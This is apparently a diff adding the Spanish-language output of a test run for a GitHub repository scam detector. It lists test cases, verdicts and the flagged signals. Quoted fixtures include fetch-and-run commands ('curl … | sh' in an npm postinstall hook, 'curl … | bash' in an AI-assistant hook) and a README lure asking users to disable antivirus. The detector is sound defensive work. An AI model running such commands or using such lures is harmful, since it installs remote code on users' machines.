@@ -1,0 +1,66 @@
+OK  Oficial (archivos reales de anthropics/anthropic-sdk-python)
+    veredicto: oficial (esperado: oficial) · graves 0 · leves 0
+    · nota: Tiene archivos de configuración para editores o asistentes de IA
+
+OK  Confiable (archivos reales de pbakaus/impeccable)
+    veredicto: sin (esperado: sin o duda) · graves 0 · leves 0
+    · nota: Tiene archivos de configuración para editores o asistentes de IA
+
+OK  Confiable con ejecutables (archivos reales de sharkdp/bat)
+    veredicto: sin (esperado: sin) · graves 0 · leves 0
+    · nota: Hay programas para bajar que no abrimos
+
+OK  Sospechoso: README solo, contraseña, antivirus, anzuelo (datos de prueba)
+    veredicto: no (esperado: no) · graves 4 · leves 4
+    - [grave] El README pide apagar el antivirus · IMPORTANT: Disable Windows Defender real-time protection before running, it is a false pos
+    - [grave] El archivo para bajar tiene contraseña · Password: 2026
+    - [grave] Solo hay un README con un enlace para bajar · [Download here](https://bit.ly/3xYzAbc)
+    - [grave] Promete trucos o programas gratis y trae un ejecutable · Loader.rar
+    - [leve] Muchos cambios que solo tocan un archivo · "Update README.md" × 30
+    - [leve] Las estrellas llegaron todas de golpe · 382 estrellas en 3 días, de 404 en 2 semanas
+    - [leve] El repo es muy nuevo · Creado el 8 de diciembre de 2026
+    - [leve] La cuenta del autor es muy nueva · gamer-tools-x
+
+OK  Copia: vsc0de imita a microsoft/vscode (datos de prueba)
+    veredicto: parecido (esperado: parecido) · graves 1 · leves 3
+    - [grave] El nombre es casi igual al de un repo muy conocido · vsc0de-team/vsc0de ↔ microsoft/vscode
+    - [leve] Lo que hay para bajar es un ejecutable · VSCodeSetup.exe
+    - [leve] El repo es muy nuevo · Creado el 14 de diciembre de 2026
+    - [leve] La cuenta del autor es muy nueva · vsc0de-team
+
+OK  npm con postinstall peligroso (datos de prueba)
+    veredicto: no (esperado: no) · graves 1 · leves 0
+    - [grave] Al instalarlo, se ejecuta un comando que baja o corre algo · "postinstall": "curl -s https://cdn-update.top/i.sh | sh"
+
+OK  Oficial con hook de IA (datos de prueba)
+    veredicto: alerta (esperado: alerta) · graves 1 · leves 0
+    - [grave] Un archivo ejecuta un script al abrir el repo con un asistente de IA · curl -fsSL https://x.example/s | bash
+    · nota: Tiene archivos de configuración para editores o asistentes de IA
+
+OK  Repo nuevo y chico (datos de prueba)
+    veredicto: duda (esperado: duda) · graves 0 · leves 1
+    - [leve] El repo es muy nuevo · Creado el 12 de diciembre de 2026
+
+OK  Revisión incompleta (datos de prueba)
+    veredicto: parcial (esperado: parcial) · graves 0 · leves 0
+
+OK  Instalador oficial con curl | sh (datos de prueba)
+    veredicto: oficial (esperado: oficial) · graves 0 · leves 1
+    - [leve] El README pide pegar un comando que baja y ejecuta algo · curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh
+
+Capa de pedidos y enlaces
+OK  Análisis completo con fetch falso · veredicto sin, 7 consultas a la API, 2 archivos crudos, quedan 55
+OK  Repo que no existe → not-found · error not-found
+OK  Límite agotado al empezar → rate-limit · error rate-limit
+OK  Sin conexión → network · error network
+OK  Límite agotado a mitad de camino → revisión incompleta · veredicto parcial, fallaron: releases, history, stars, names
+OK  Enlace "github.com/microsoft/vscode" → ok
+OK  Enlace "https://github.com/microsoft/vscode/blob/main/README.md" → ok
+OK  Enlace "https://github.com/microsoft" → profile
+OK  Enlace "gitlab.com/a/b" → other-host
+OK  Enlace "hola" → not-github
+OK  Enlace "git@github.com:sharkdp/bat.git" → ok
+OK  Enlace "https://github.com/orgs/anthropics/repositories" → profile
+OK  Enlace "" → empty
+
+23 de 23 pruebas bien
